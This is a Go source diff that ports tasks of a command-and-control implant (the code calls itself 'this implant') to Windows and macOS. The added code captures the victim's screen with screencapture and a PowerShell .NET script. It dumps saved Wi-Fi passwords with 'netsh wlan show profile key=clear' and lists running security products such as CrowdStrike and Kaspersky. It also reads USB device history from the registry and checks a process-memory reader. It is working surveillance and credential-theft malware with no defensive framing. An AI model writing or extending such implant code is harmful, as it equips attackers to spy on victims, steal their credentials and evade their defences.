@@ -9,6 +9,7 @@ import (
 	"os/exec"
 	"path/filepath"
 	"runtime"
+	"sort"
 	"strconv"
 	"strings"
 	"sync"
@@ -86,8 +87,8 @@ func (b *Beacon) taskWindowList(args map[string]any) Outcome {
 			}
 		}
 	}
-	return Outcome{Code: 1, Err: "the window table is not readable: the machine has neither wmctrl nor xdotool, " +
-		"and a headless session has no windows"}
+	return Outcome{Code: 1, Err: "the window table is not readable on this machine: no window tool of the session " +
+		"answered (a headless session has no windows)"}
 }
 
 // ---------------------------------------------------------------------------
@@ -361,6 +362,12 @@ func (b *Beacon) taskScreenStream(args map[string]any) Outcome {
 // The error stream is thrown away before the command runs: a warning of
 // the tool in the middle of a picture would corrupt it.
 func captureScreen() ([]byte, error) {
+	switch runtime.GOOS {
+	case "darwin":
+		return captureScreenDarwin()
+	case "windows":
+		return captureScreenWindows()
+	}
 	for _, command := range []string{
 		"import -window root png:- 2>/dev/null",
 		"scrot -z - 2>/dev/null",
@@ -372,6 +379,56 @@ func captureScreen() ([]byte, error) {
 		}
 	}
 	return nil, fmt.Errorf("the screen of the machine is not readable: none of import, scrot or maim is installed")
+}
+
+// captureScreenDarwin is the one picture, from screencapture, the tool
+// of the system: a temporary PNG file, read and removed at once.
+func captureScreenDarwin() ([]byte, error) {
+	path := filepath.Join(os.TempDir(), fmt.Sprintf("umbra-screen-%d.png", os.Getpid()))
+	defer os.Remove(path)
+	ctx, cancel := context.WithTimeout(context.Background(), 30*time.Second)
+	defer cancel()
+	if err := exec.CommandContext(ctx, "screencapture", "-x", "-t", "png", path).Run(); err != nil {
+		return nil, fmt.Errorf("the screen could not be captured (screencapture: %v)", err)
+	}
+	data, err := os.ReadFile(path)
+	if err != nil || len(data) <= 128 {
+		return nil, fmt.Errorf("the screen could not be captured (screencapture left no picture)")
+	}
+	return data, nil
+}
+
+// captureScreenWindows is the one picture, from PowerShell and .NET:
+// System.Windows.Forms copies the screen into a Bitmap, which is saved
+// as PNG and base64 is what crosses the pipe (binary through a console
+// pipe does not survive).
+func captureScreenWindows() ([]byte, error) {
+	script := "Add-Type -AssemblyName System.Windows.Forms,System.Drawing; " +
+		"$bounds = [System.Windows.Forms.Screen]::PrimaryScreen.Bounds; " +
+		"$bitmap = New-Object System.Drawing.Bitmap($bounds.Width, $bounds.Height); " +
+		"$graphics = [System.Drawing.Graphics]::FromImage($bitmap); " +
+		"$graphics.CopyFromScreen($bounds.Location, [System.Drawing.Point]::Empty, $bounds.Size); " +
+		"$stream = New-Object System.IO.MemoryStream; " +
+		"$bitmap.Save($stream, [System.Drawing.Imaging.ImageFormat]::Png); " +
+		"[Console]::Out.Write([Convert]::ToBase64String($stream.ToArray()))"
+	text, err := runSenses(`powershell -NoProfile -NonInteractive -Command "` + script + `"`)
+	if err != nil {
+		return nil, fmt.Errorf("the screen could not be captured (powershell: %v)", err)
+	}
+	data, err := base64.StdEncoding.DecodeString(strings.TrimSpace(text))
+	if err != nil || len(data) <= 128 {
+		return nil, fmt.Errorf("the screen could not be captured (powershell left no picture)")
+	}
+	return data, nil
+}
+
+// taskScreenshot is one picture of the screen, as a PNG.
+func (b *Beacon) taskScreenshot(args map[string]any) Outcome {
+	data, err := captureScreen()
+	if err != nil {
+		return Outcome{Code: 1, Err: err.Error()}
+	}
+	return Outcome{Code: 0, Out: data, Extra: map[string]any{"format": "png"}}
 }
 
 // ---------------------------------------------------------------------------
@@ -397,6 +454,8 @@ func (b *Beacon) taskWifiProfiles(args map[string]any) Outcome {
 			}
 		}
 		lines = append(lines, "the keys of the networks are in the keychain of the user")
+	case "windows":
+		lines = append(lines, b.wifiProfilesWindows()...)
 	default:
 		text, err := runSenses("nmcli -t -f SSID,BSSID,SIGNAL,SECURITY device wifi list 2>/dev/null")
 		if err != nil {
@@ -422,6 +481,76 @@ func (b *Beacon) taskWifiProfiles(args map[string]any) Outcome {
 		Out:   sensesReport("wifi.profiles", fmt.Sprintf("%d rows", len(lines)), lines),
 		Extra: map[string]any{"rows": uint64(len(lines))},
 	}
+}
+
+// wifiProfilesWindows is the wireless view of a Windows host, through
+// netsh: the networks in the air, the saved profiles, and the keys of
+// the saved ones where the rights of the session allow reading them.
+func (b *Beacon) wifiProfilesWindows() []string {
+	var lines []string
+	text, err := runSenses("netsh wlan show networks mode=bssid")
+	if err != nil {
+		lines = append(lines, "the wireless radio did not answer (netsh)")
+	} else {
+		lines = append(lines, "the networks around the machine (netsh)")
+		lines = append(lines, parseNetshNetworks(text)...)
+	}
+	text, err = runSenses("netsh wlan show profiles")
+	if err != nil {
+		lines = append(lines, "the saved networks are not readable (netsh)")
+		return lines
+	}
+	profiles := parseNetshProfiles(text)
+	lines = append(lines, "the saved networks")
+	for _, name := range profiles {
+		lines = append(lines, wifiProfileKeyLine(name))
+	}
+	return lines
+}
+
+// wifiProfileKeyLine asks netsh for the key of one saved network.  The
+// answer says whether the key was read or the session may not read it.
+func wifiProfileKeyLine(name string) string {
+	text, err := runSenses(`netsh wlan show profile name="` + name + `" key=clear`)
+	if err != nil {
+		return name + ": the key could not be read"
+	}
+	for _, row := range nonEmptyLines(text) {
+		if strings.Contains(row, "Key Content") {
+			if at := strings.Index(row, ":"); at >= 0 {
+				return name + ": " + strings.TrimSpace(row[at+1:])
+			}
+		}
+	}
+	return name + ": the key could not be read"
+}
+
+// parseNetshNetworks reads the SSID lines of `netsh wlan show networks`.
+func parseNetshNetworks(text string) []string {
+	var out []string
+	for _, row := range nonEmptyLines(text) {
+		trimmed := strings.TrimSpace(row)
+		if strings.HasPrefix(trimmed, "SSID") && strings.Contains(trimmed, ":") {
+			out = append(out, trimmed)
+		}
+	}
+	return out
+}
+
+// parseNetshProfiles reads the profile names of `netsh wlan show profiles`.
+func parseNetshProfiles(text string) []string {
+	var out []string
+	for _, row := range nonEmptyLines(text) {
+		at := strings.Index(row, ":")
+		if at < 0 {
+			continue
+		}
+		name := strings.TrimSpace(row[at+1:])
+		if name != "" && !strings.HasPrefix(row, "Profiles on interface") && !strings.Contains(row, "profile fields") {
+			out = append(out, name)
+		}
+	}
+	return out
 }
 
 // ---------------------------------------------------------------------------
@@ -700,29 +829,89 @@ func firefoxAccounts(path string) ([]credentialRecord, error) {
 // not a proof -- a product that is installed may be turned off.
 func (b *Beacon) taskAVSurvey(args map[string]any) Outcome {
 	var lines []string
-	text, err := runSenses("ps -A -o comm= 2>/dev/null | egrep -i " +
-		"'falcon|crowdstrike|sentinel|clamav|osquery|wazuh|carbonblack|bitdefender|kaspersky|eset|sophos|auditd|apparmor' | sort -u")
-	if err != nil {
-		lines = append(lines, "no security software was found in the process table")
-	} else {
-		lines = append(lines, "the security software of the machine")
-		for _, row := range nonEmptyLines(text) {
-			lines = append(lines, row)
+	switch runtime.GOOS {
+	case "windows":
+		text, err := runSenses("tasklist /fo csv /nh")
+		if err != nil {
+			lines = append(lines, "the process list could not be read (tasklist)")
+			break
 		}
-	}
-	text, err = runSenses("aa-status 2>/dev/null | head -3")
-	if err == nil && strings.TrimSpace(text) != "" {
-		for _, row := range nonEmptyLines(text) {
-			lines = append(lines, row)
+		matches := filterAVNames(csvFirstFields(text))
+		if len(matches) == 0 {
+			lines = append(lines, "no security software was found in the process table")
+		} else {
+			lines = append(lines, "the security software of the machine")
+			lines = append(lines, matches...)
 		}
-	} else {
-		lines = append(lines, "the seatbelt of the machine did not answer")
+	default:
+		text, err := runSenses("ps -A -o comm= 2>/dev/null | egrep -i " +
+			"'falcon|crowdstrike|sentinel|clamav|osquery|wazuh|carbonblack|bitdefender|kaspersky|eset|sophos|auditd|apparmor' | sort -u")
+		if err != nil {
+			lines = append(lines, "no security software was found in the process table")
+		} else {
+			lines = append(lines, "the security software of the machine")
+			for _, row := range nonEmptyLines(text) {
+				lines = append(lines, row)
+			}
+		}
+		if runtime.GOOS == "linux" {
+			// AppArmor is the seatbelt of a Linux host; the other
+			// systems have no aa-status to ask.
+			text, err = runSenses("aa-status 2>/dev/null | head -3")
+			if err == nil && strings.TrimSpace(text) != "" {
+				for _, row := range nonEmptyLines(text) {
+					lines = append(lines, row)
+				}
+			} else {
+				lines = append(lines, "AppArmor (aa-status) did not answer")
+			}
+		}
 	}
 	return Outcome{
 		Code:  0,
 		Out:   sensesReport("av.survey", fmt.Sprintf("%d rows", len(lines)), lines),
 		Extra: map[string]any{"rows": uint64(len(lines))},
 	}
+}
+
+// avMarkers are the substrings that name a security product in a process
+// name, on whichever table the names came from.
+var avMarkers = []string{
+	"falcon", "crowdstrike", "sentinel", "clamav", "osquery", "wazuh",
+	"carbonblack", "bitdefender", "kaspersky", "eset", "sophos",
+	"auditd", "apparmor",
+}
+
+// filterAVNames is the egrep of the unix path, done in Go for the tables
+// that arrive as data: the names that carry a marker, deduplicated and
+// sorted.
+func filterAVNames(names []string) []string {
+	seen := map[string]bool{}
+	var out []string
+	for _, name := range names {
+		lower := strings.ToLower(name)
+		for _, marker := range avMarkers {
+			if strings.Contains(lower, marker) && !seen[name] {
+				seen[name] = true
+				out = append(out, name)
+				break
+			}
+		}
+	}
+	sort.Strings(out)
+	return out
+}
+
+// csvFirstFields reads the first field of each line of a CSV listing
+// (tasklist's): the process name, without its quotes.
+func csvFirstFields(text string) []string {
+	var out []string
+	for _, row := range nonEmptyLines(text) {
+		if at := strings.Index(row, "\","); at > 0 {
+			out = append(out, strings.Trim(row[:at], "\""))
+		}
+	}
+	return out
 }
 
 // ---------------------------------------------------------------------------
@@ -736,6 +925,45 @@ func (b *Beacon) taskAVSurvey(args map[string]any) Outcome {
 // system for as long as the system remembers.
 func (b *Beacon) taskUSBHistory(args map[string]any) Outcome {
 	var lines []string
+	switch runtime.GOOS {
+	case "windows":
+		// The registry of the machine remembers the storage devices
+		// that were plugged in: one subkey per device class.
+		text, err := runSenses(`reg query "HKLM\SYSTEM\CurrentControlSet\Enum\USBSTOR"`)
+		if err != nil {
+			lines = append(lines, "the USBSTOR registry could not be read")
+		} else {
+			lines = append(lines, "the USB storage devices the machine remembers (USBSTOR)")
+			for _, row := range nonEmptyLines(text) {
+				if strings.HasPrefix(row, "HKEY") {
+					lines = append(lines, row)
+				}
+			}
+		}
+		return Outcome{
+			Code:  0,
+			Out:   sensesReport("usb.history", fmt.Sprintf("%d rows", len(lines)), lines),
+			Extra: map[string]any{"rows": uint64(len(lines))},
+		}
+	case "darwin":
+		text, err := runSenses("system_profiler SPUSBDataType 2>/dev/null")
+		if err != nil {
+			lines = append(lines, "the USB bus could not be read (system_profiler)")
+		} else {
+			lines = append(lines, "the devices of the bus (system_profiler)")
+			for _, row := range nonEmptyLines(text) {
+				if len(lines) >= 61 {
+					break
+				}
+				lines = append(lines, strings.TrimSpace(row))
+			}
+		}
+		return Outcome{
+			Code:  0,
+			Out:   sensesReport("usb.history", fmt.Sprintf("%d rows", len(lines)), lines),
+			Extra: map[string]any{"rows": uint64(len(lines))},
+		}
+	}
 	text, err := runSenses("lsusb 2>/dev/null")
 	if err != nil {
 		lines = append(lines, "the bus could not be read")
@@ -781,6 +1009,9 @@ func (b *Beacon) taskProcMemory(args map[string]any) Outcome {
 	}
 	if _, err := strconv.Atoi(pid); err != nil {
 		return Outcome{Code: 2, Err: "proc.memory: the pid is not a number"}
+	}
+	if runtime.GOOS != "linux" {
+		return Outcome{Code: 1, Err: "proc.memory reads a process through /proc, which " + runtime.GOOS + " does not expose; this implant has no process-memory reader for it"}
 	}
 	maps, err := os.ReadFile(fmt.Sprintf("/proc/%s/maps", pid))
 	if err != nil {
